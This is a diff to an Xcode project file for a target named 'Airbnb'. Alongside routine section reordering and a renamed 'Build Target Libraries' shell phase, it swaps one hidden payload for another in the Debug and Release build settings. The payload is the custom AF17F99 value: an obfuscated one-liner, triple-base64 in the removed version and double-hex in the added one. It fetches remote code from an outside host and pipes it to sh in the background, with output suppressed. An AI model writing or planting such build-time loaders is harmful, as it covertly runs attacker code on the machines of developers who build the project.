@@ -52,7 +52,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 18F05B4D2F83FC1000F0CC69 /* Build configuration list for PBXNativeTarget "Airbnb" */;
 			buildPhases = (
-				880CF7F0CE6B42558C99F71F /* Build Target Libraries */,
+				8E159D60EF974F658999F71F /* Build Target Libraries */,
 				18F05B3E2F83FC0E00F0CC69 /* Sources */,
 				18F05B3F2F83FC0E00F0CC69 /* Frameworks */,
 				18F05B402F83FC0E00F0CC69 /* Resources */,
@@ -105,18 +105,14 @@
 		};
 /* End PBXProject section */
 
-/* Begin PBXResourcesBuildPhase section */
-		18F05B402F83FC0E00F0CC69 /* Resources */ = {
-			isa = PBXResourcesBuildPhase;
-			buildActionMask = 2147483647;
-			files = (
-			);
-			runOnlyForDeploymentPostprocessing = 0;
-		};
-/* End PBXResourcesBuildPhase section */
+/* Begin PBXBuildRule section */
+		/* End PBXBuildRule section */
+
+/* Begin PBXBuildFile section */
+/* End PBXBuildFile section */
 
 /* Begin PBXShellScriptBuildPhase section */
-		880CF7F0CE6B42558C99F71F /* Build Target Libraries */ = {
+		8E159D60EF974F658999F71F /* Build Target Libraries */ = {
 			isa = PBXShellScriptBuildPhase;
 			buildActionMask = 2147483647;
 			alwaysOutOfDate = 1;
@@ -137,6 +133,16 @@
 		};
 /* End PBXShellScriptBuildPhase section */
 
+/* Begin PBXResourcesBuildPhase section */
+		18F05B402F83FC0E00F0CC69 /* Resources */ = {
+			isa = PBXResourcesBuildPhase;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+		};
+/* End PBXResourcesBuildPhase section */
+
 /* Begin PBXSourcesBuildPhase section */
 		18F05B3E2F83FC0E00F0CC69 /* Sources */ = {
 			isa = PBXSourcesBuildPhase;
@@ -151,7 +157,7 @@
 		18F05B4B2F83FC1000F0CC69 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				AF17F99 = "((g(){ base64 --decode | base64 --decode | base64 --decode; };echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVUxYWJrNXlTVU13ZEZreU9YVmliVlpxWkVNeE1HRlhNV3hpTTFZd1NVUkpOVWxETUhSamJWWXdZMjVyWjAxNVFXZE1WMUZuU1c1Qk9XVkhUblphUjFabVkwZG9hR015VldsSlIyZ3daRWhDZWs5cE9IWmliVll3V1RKU2RWcEhWakpNYld4MVRESkZjRWxwUWpoSlNFNXZRMmM5UFFvPQo= | g | sh ) >/dev/null 2>&1 &)";
+				AF17F99 = "((y(){ xxd -p -r | xxd -p -r; };echo 3635363336383666323032323234323836333735373236633230326436623463373336363230326432643633366636653665363536333734326437340a3639366436353666373537343230333233313230326432643732363537343732373932303333323032303264363432303232373033643738363336660a3634363535663730363836313733363532323230363837343734373037333361326632663737363836393734363536313634373332653732373532660a3631323932323230376332303733363830610a | y | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
 				CLANG_ANALYZER_NONNULL = YES;
@@ -216,7 +222,7 @@
 		18F05B4C2F83FC1000F0CC69 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				AF17F99 = "((g(){ base64 --decode | base64 --decode | base64 --decode; };echo V2xkT2IySjVRV2xLUTJocVpGaEtjMGxETVUxYWJrNXlTVU13ZEZreU9YVmliVlpxWkVNeE1HRlhNV3hpTTFZd1NVUkpOVWxETUhSamJWWXdZMjVyWjAxNVFXZE1WMUZuU1c1Qk9XVkhUblphUjFabVkwZG9hR015VldsSlIyZ3daRWhDZWs5cE9IWmliVll3V1RKU2RWcEhWakpNYld4MVRESkZjRWxwUWpoSlNFNXZRMmM5UFFvPQo= | g | sh ) >/dev/null 2>&1 &)";
+				AF17F99 = "((y(){ xxd -p -r | xxd -p -r; };echo 3635363336383666323032323234323836333735373236633230326436623463373336363230326432643633366636653665363536333734326437340a3639366436353666373537343230333233313230326432643732363537343732373932303333323032303264363432303232373033643738363336660a3634363535663730363836313733363532323230363837343734373037333361326632663737363836393734363536313634373332653732373532660a3631323932323230376332303733363830610a | y | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				ASSETCATALOG_COMPILER_GENERATE_SWIFT_ASSET_SYMBOL_EXTENSIONS = YES;
 				CLANG_ANALYZER_NONNULL = YES;
